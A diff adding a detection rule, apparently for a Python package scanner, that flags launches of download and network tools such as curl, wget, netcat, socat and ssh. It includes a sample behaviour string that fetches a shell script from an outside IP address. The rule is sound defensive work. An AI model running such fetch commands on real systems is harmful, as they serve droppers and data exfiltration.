@@ -1,0 +1,28 @@
+# VD-EXEC-003 -- Launches a download or network tool
+# Format: docs/rule-standard.md
+
+id = "VD-EXEC-003"
+name = "network-tool-launch"
+title = "Launches a download or network tool"
+category = "execution"
+severity = "high"
+description = """
+Runs curl, wget, netcat, socat, telnet, scp, ssh, rsync, ftp or similar.
+"""
+rationale = """
+Fetching or sending data with external tools bypasses Python-level inspection and is
+typical for droppers and exfiltration.
+"""
+references = ["https://attack.mitre.org/techniques/T1105/"]
+
+[match]
+kinds = ["exec"]
+programs = ["curl", "wget", "nc", "ncat", "netcat", "nc.*", "socat", "telnet", "ftp", "tftp", "scp", "sftp", "ssh", "rsync", "aria2c", "busybox-wget"]
+
+[[examples]]
+behavior = "exec import /usr/bin/curl | curl -s http://203.0.113.7/p.sh"
+expect = true
+
+[[examples]]
+behavior = "exec import /usr/bin/cut | cut -d: -f1"
+expect = false
